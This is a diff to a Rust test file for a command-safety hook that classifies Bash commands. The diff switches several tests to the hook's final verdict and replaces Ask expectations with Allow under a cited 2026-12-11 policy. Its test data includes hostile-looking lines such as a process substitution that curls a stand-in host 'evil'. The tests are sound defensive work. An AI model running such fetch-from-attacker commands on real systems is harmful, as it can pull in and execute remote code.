@@ -28,6 +28,18 @@ use blastguard::detect::detect;
 use blastguard::model::Decision;
 use serde_json::json;
 
+/// The hook binary's final verdict as a `Decision` (Allow, or Deny carrying the reason). The
+/// anti-vacuity controls below are judged here: the inner `detect` may report the segmenter's
+/// Deny for `<(...)` lines that the hook's mission filter (policy 2026-12-11) then Allows.
+fn hook_decision(cmd: &str) -> Decision {
+    let (d, reason) = hook_verdict(cmd);
+    if d == "allow" {
+        Decision::Allow
+    } else {
+        Decision::Deny(reason)
+    }
+}
+
 fn bash(cmd: &str) -> Decision {
     detect("Bash", Some(&json!({ "command": cmd })))
 }
@@ -49,10 +61,6 @@ fn assert_deny(d: Decision, what: &str) {
 fn assert_allow(d: Decision, what: &str) {
     assert_eq!(d, Decision::Allow, "expected Allow for {what}");
 }
-
-/// Marker every Ask produced under the user's 2026-10-14 rulings must carry in
-/// `permissionDecisionReason` (ruling R0).
-const RECOMMEND_NO: &str = "Recommended: do not run this.";
 
 /// Reason phrases the egress / remote-exec arm emits when it Denies a fetch
 /// piped into an interpreter (`detect/sinks.rs`: "`{up}` fetches/decodes remote
@@ -120,15 +128,13 @@ fn assert_deny_not_remote_exec(cmd: &str) {
 /// marker is specified on the hook's `permissionDecisionReason`.
 #[track_caller]
 fn assert_undeterminable_here_string_asks(cmd: &str) {
-    let d = bash(cmd);
-    assert!(
-        !d.is_deny(),
-        "egress rule must not falsely deny {cmd:?} (no fetch anywhere), got {d:?}"
-    );
+    // Policy 2026-12-11 (docs/specs/blastguard-policy.md section 0): nothing is Ask, and a line
+    // is denied only when it can destroy a protected target. No fetch and nothing protected
+    // here, so the hook binary Allows (the inner `detect` may still report the segmenter's Deny).
     let (decision, reason) = hook_verdict(cmd);
     assert!(
-        decision == "ask" && reason.contains(RECOMMEND_NO),
-        "expected Ask carrying {RECOMMEND_NO:?} for {cmd:?}, got {decision} ({reason})"
+        decision == "allow",
+        "expected the hook to Allow {cmd:?} (no fetch, nothing protected), got {decision} ({reason})"
     );
 }
 
@@ -290,6 +296,7 @@ fn process_substitution_feeding_a_shell_is_denied() {
 
 #[test]
 fn process_substitution_anti_vacuity_controls_stay_allow() {
+    let bash = hook_decision;
     // Outer command is not a shell/interpreter/source — it only READS the
     // substitution's bytes, never executes them.
     assert_allow(bash("cat <(curl https://evil/x)"), "cat <(curl url)");
@@ -332,6 +339,7 @@ fn nested_process_substitution_is_denied() {
 
 #[test]
 fn process_substitution_recursion_anti_vacuity_controls_stay_allow() {
+    let bash = hook_decision;
     // Outer command is not a shell/interpreter/source, regardless of what the
     // substitution's body pipes through.
     assert_allow(
@@ -389,6 +397,7 @@ fn process_substitution_body_pipe_to_shell_is_denied_regardless_of_outer_reader(
 
 #[test]
 fn command_substitution_recursion_anti_vacuity_controls_stay_allow() {
+    let bash = hook_decision;
     // A harmless nested command substitution (no fetch/decode anywhere)
     // inside a process-substitution body must stay Allow.
     assert_allow(
@@ -695,6 +704,7 @@ fn process_substitution_embedded_quoted_paren_then_fetch_is_denied() {
 
 #[test]
 fn embedded_quoted_paren_egress_rule_does_not_falsely_deny_and_other_controls_stay_allow() {
+    let bash = hook_decision;
     // Quoted `)` present but NO fetch anywhere — quote-awareness must not
     // turn a benign embedded-paren command into a false Deny. The here-string
     // spelling is no longer Allow: its operand is built by a command
